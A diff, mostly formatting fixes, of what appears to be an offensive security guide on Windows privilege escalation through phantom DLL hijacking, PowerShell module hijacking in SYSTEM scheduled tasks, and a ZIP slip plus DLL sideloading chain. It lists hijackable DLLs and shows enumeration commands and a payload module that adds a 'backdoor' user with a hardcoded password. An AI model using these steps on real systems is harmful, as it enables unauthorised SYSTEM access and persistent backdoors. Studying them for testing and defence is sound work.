@@ -39,7 +39,7 @@ strace -f -e trace=stat,execve -o /tmp/trace.log <application>
 ### Common Phantom DLL Targets
 
 | DLL Name | Loading Service | Default Presence |
-|---|---|---|
+| --- | --- | --- |
 | `ualapi.dll` | Windows Print Spooler (`spoolsv.exe`) | Not present on Windows 10 by default |
 | `wow64log.dll` | `netsh.exe` 32-bit subprocess | Absent by default |
 | `wlanapi.dll` | Various services on systems without WiFi | Absent on some server configurations |
@@ -100,7 +100,7 @@ icacls C:\<Application>\Tasks\ | findstr /i "users everyone"
 ```
 
 | Condition | Check |
-| ---|---|
+| --- | --- |
 | Script runs as SYSTEM | `schtasks /query /fo list /v` |
 | Script dir allows user-created subdirs | `icacls` — look for `(CI)(AD)(WD)` for Users |
 | Script uses unqualified `Import-Module` | `Select-String -Pattern "import-module\s+'[^\\:]+"` |
@@ -111,6 +111,7 @@ echo New-Item C:\pwned.txt > WindowsPowerShell\Modules\webAdministration\webAdmi
 ```
 
 Or add backdoor user:
+
 ```powershell
 # webAdministration.psm1
 net user backdoor P@ssw0rd123 /add
@@ -155,6 +156,7 @@ net stop spooler && net start spooler
 ## Variant 4: ZIP Slip + DLL Sideloading Chain
 
 Four weaknesses chained:
+
 1. User-writable JSON config controls download URLs for SYSTEM-level service
 2. Service extracts ZIP w/o sanitizing filenames → zip slip (path traversal)
 3. SYSTEM-invoked binary (`netsh.exe`) loads `C:\Windows\System32\wow64log.dll` — doesn't exist by default
